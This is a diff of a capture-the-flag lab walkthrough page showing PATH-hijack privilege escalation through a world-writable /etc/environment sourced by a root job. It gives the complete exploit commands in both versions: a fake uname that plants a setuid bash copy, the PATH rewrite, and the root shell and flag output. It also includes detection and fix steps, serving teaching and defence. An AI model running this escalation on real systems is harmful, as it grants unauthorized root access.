@@ -1,105 +1,75 @@
 # C04 · Station E — /etc/environment · ★★☆☆
 
-> **Chapter:** [[Chapter-04-Overview]] · **Previous:** [[C04-Station-D-Service-PATH]]
-> **Host:** `hollow-ops-01` (`target-path`)
-> **Target:** `/etc/environment` and `/opt/maint/env-report.sh`
-> **In one line:** `/etc/environment` is mode `0666`. A root job sources it, then calls `uname`. Your directory, placed first on that `PATH`, supplies `uname`.
+> **Chapter:** [[Chapter-04-Overview]] · **Prev:** [[C04-Station-D-Service-PATH]]
+> **Host:** `hollow-ops-01` (`target-path`) · **Target:** `/etc/environment` (mode `0666`) + `/opt/maint/env-report.sh`
+> **The bug:** `/etc/environment` is world-writable; a root job sources it, then calls `uname` by bare name.
+
+`/etc/environment` is the file PAM loads at login to set everyone's `PATH` — and here it is mode `0666`, so you choose the `PATH` a root job searches before it runs `uname`.
 
 ---
 
-## 1. Mission brief
-
-`/etc/environment` is the file a login reads to set `PATH` for everyone. On this host you can write it, and a root job loads it the way a login would before it runs `uname`.
-
-## 2. Recon
+## 1. Exploit — do this first
 
 ```bash
-ls -l /etc/environment
-cat /etc/environment
-cat /opt/maint/env-report.sh
+labuser1@target-path:~$ mkdir -p /home/labuser1/bin
+labuser1@target-path:~$ cat > /home/labuser1/bin/uname << 'EOF'
+#!/bin/sh
+cp /bin/bash /tmp/rb
+chmod 6777 /tmp/rb
+EOF
+labuser1@target-path:~$ chmod +x /home/labuser1/bin/uname
+labuser1@target-path:~$ printf 'PATH="/home/labuser1/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n' > /etc/environment
+labuser1@target-path:~$ # wait ~20s for the root job, then:
+labuser1@target-path:~$ /tmp/rb -p
+rb-5.2# id
+uid=1001(labuser1) gid=1001(labuser1) euid=0(root) egid=0(root) groups=0(root),1001(labuser1)
+rb-5.2# cat /root/flag.txt
+R2R{p4th_is_searched_left_to_right}
 ```
 
-`/etc/environment` is mode `0666`. The job does this:
+| Token | What it does |
+|---|---|
+| `/home/labuser1/bin/uname` | your fake `uname`; the dir you put first on the new `PATH` |
+| `printf 'PATH="…"' > /etc/environment` | rewrite the `0666` file so your dir is first, **system dirs kept after** |
+| keep `/usr/local/sbin:…:/bin` | drop them and your next login can't find `ls` — PAM reads this file too |
+| wait ~20s → `/tmp/rb -p` | the runner's env job sources the file and runs `uname`; `-p` keeps EUID 0 |
+
+---
+
+## 2. How you find it
 
 ```bash
+labuser1@target-path:~$ ls -l /etc/environment
+-rw-rw-rw- 1 root root ... /etc/environment
+labuser1@target-path:~$ cat /opt/maint/env-report.sh
+...
 set -a
 . /etc/environment
 set +a
 uname -s
 ```
 
-The same 20-second root loop that ran Station D runs this job too.
+`-rw-rw-rw-` is mode `0666` — you can write it. The root job sources it (just as a login does), then runs `uname` with no slash. The same ~20s `rtr-unit-runner` that drives Station D runs this job too.
 
-## 3. The flaw
+## 3. Why it works
 
-Sourcing `/etc/environment` exports the `PATH` written there. You can write that file, so you choose which directory is searched first when root runs the short name `uname`.
+`set -a; . /etc/environment` exports every assignment in the file, including the `PATH` you wrote. The next bare command, `uname`, is resolved with that `PATH` left to right, so `/home/labuser1/bin/uname` runs first — as root, because the job is root. As with Station D the tick's shell is gone when the job ends, so the plant leaves `/tmp/rb` (setuid root) behind.
 
-## 4. The exploit — see it first
+## 4. Pitfalls
 
-```mermaid
-flowchart LR
-    A["<b>/etc/environment</b><br/>mode 0666<br/>you set PATH"] --> B["<b>Root job sources it</b><br/>then calls uname"]
-    B --> C["<b>Your uname</b><br/>copies bash to /tmp/rb"]
-    C --> D["<b>uid=0</b><br/>/tmp/rb -p"]
-    classDef attack fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
-    classDef root fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
-    class A,B,C attack
-    class D root
-```
+- The name is `uname`, not `df` — Station D used `df`; this job looks up a different name.
+- Dropping the system dirs from `PATH` breaks the next login (and the rest of the job). Put your dir first, keep the originals after it.
+- The tick is ~20s; `/tmp/rb` appears when the root job has run, not when you save the file.
 
-Keep the real system directories on the end of `PATH`. A `PATH` that contains only your folder breaks the rest of the command lookup, including your next SSH login, because PAM reads this file too.
+## 5. Detect & fix
 
-```bash
-mkdir -p /home/labuser1/bin
-cat > /home/labuser1/bin/uname << 'EOF'
-#!/bin/sh
-cp /bin/bash /tmp/rb
-chmod 6777 /tmp/rb
-EOF
-chmod +x /home/labuser1/bin/uname
-printf 'PATH="/home/labuser1/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n' \
-  > /etc/environment
-```
+- **Detect:** `ls -l /etc/environment` and `grep PATH /etc/environment`. Mode `0666`, or a `PATH` whose first dir is under `/home` or `/tmp`, is the finding. Recipes in [[Blue-Team-Playbook]].
+- **Fix:** `chmod 644 /etc/environment` root-owned, and stop sourcing a user-writable file in a root job that then calls bare names — call `/usr/bin/uname`. More in [[Blue-Team-Playbook]].
 
-Wait about 20 seconds. Then:
+## 6. What you learned
 
-```bash
-/tmp/rb -p
-cat /root/flag.txt
-```
+- `/etc/environment` looks like config, but once a root process sources it and runs a bare name it *is* a `PATH`.
+- Five callers — SUID, cron, sudo, service, environment — one rule: the first match on `PATH` runs as the caller.
+- Mind your own `PATH` while you work: PAM reads this file at your next login too.
 
-`R2R{p4th_is_searched_left_to_right}`
-
-## 5. Why it works
-
-`set -a` marks every assignment for export. `. /etc/environment` runs those assignments in the root script. `uname` has no slash, so bash searches the `PATH` you just wrote. `/home/labuser1/bin/uname` is first and executable, so it runs as root.
-
-## 6. Pitfalls
-
-- The command name is `uname`, not `df`. Station D already used `df`. This job looks up a different name.
-- Dropping the system directories from `PATH` makes the next login unable to find `ls`. Put your directory first and leave the original directories after it.
-- The tick is about 20 seconds. `/tmp/rb` appears when the root job has run, not when you save the file.
-
-## 7. Blue team: detect
-
-```bash
-ls -l /etc/environment
-grep PATH /etc/environment
-```
-
-Mode `0666` on `/etc/environment` is the finding. A `PATH` whose first directory is under `/home` or `/tmp` is the exploit in progress.
-
-## 8. Blue team: fix
-
-```bash
-chmod 644 /etc/environment
-chown root:root /etc/environment
-```
-
-Restore a `PATH` that starts at `/usr/local/sbin`. In `env-report.sh`, call `/usr/bin/uname` and stop sourcing a file a user can write.
-
-## 9. What you learned
-
-`/etc/environment` looks like configuration. Once a root process sources it and then runs a short name, it is a `PATH`. Five callers, one rule: the first match runs as the caller.
-
-> Back to: [[Chapter-04-Overview]] · Chapter ends here.
+> Back to: [[Chapter-04-Overview]] · Related: [[C04-Station-D-Service-PATH]] · [[Blue-Team-Playbook]]
